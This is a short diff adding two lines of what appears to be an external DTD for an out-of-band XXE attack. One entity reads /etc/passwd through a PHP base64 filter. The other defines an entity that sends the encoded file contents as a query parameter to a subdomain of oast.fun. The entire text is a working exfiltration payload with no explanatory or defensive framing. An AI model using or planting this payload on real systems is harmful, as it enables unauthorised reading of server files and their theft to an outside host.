@@ -1,0 +1,2 @@
+<!ENTITY % data SYSTEM "php://filter/read=convert.base64-encode/resource=file:///etc/passwd">
+<!ENTITY % param1 "<!ENTITY exfil SYSTEM 'http://sedtetzdmsorjjtpiexjklhnou4ifjt5v.oast.fun/?x=%data;'>">
